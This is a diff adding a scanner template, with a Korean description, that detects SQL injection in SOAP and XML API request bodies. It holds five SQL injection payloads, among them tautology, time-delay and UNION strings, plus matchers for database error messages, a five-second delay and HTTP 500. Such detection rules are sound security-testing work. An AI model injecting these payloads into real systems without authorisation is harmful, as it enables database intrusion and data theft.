@@ -1,0 +1,38 @@
+id: sqli-soap-xml
+
+info:
+  name: 'SQL Injection via SOAP / XML API Input'
+  severity: 'high'
+  description: |
+    SOAP 웹서비스 및 XML API 요청 본문의 엘리먼트 값에
+    SQL 페이로드를 삽입하는 SQLi 탐지.
+
+definition:
+  method: ['POST']
+  position: ['body']
+
+payloads:
+  - "1' OR '1'='1"
+  - "1 OR 1=1--"
+  - "1' AND SLEEP(5)--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "1 UNION SELECT NULL--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sqlexception'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
